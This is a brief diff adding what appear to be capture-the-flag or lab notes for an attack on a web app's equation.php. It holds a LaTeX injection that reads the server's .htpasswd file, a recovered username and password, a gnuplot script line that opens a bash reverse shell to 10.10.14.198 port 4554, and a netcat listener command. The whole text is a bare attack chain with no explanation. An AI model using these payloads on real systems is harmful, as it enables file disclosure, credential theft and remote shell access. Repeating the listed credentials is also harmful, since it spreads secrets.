@@ -1,0 +1,10 @@
+equation.php:
+input: $\lstinputlisting{/var/www/dev/.htpasswd}
+
+user: vdaisley
+pass: calculus20
+
+--> /opt/gnuplot/kevgo.plt:
+system '/bin/bash -c "bash -i >& /dev/tcp/10.10.14.198/4554 0>&1"'
+
+$ nc -lvnp 4554
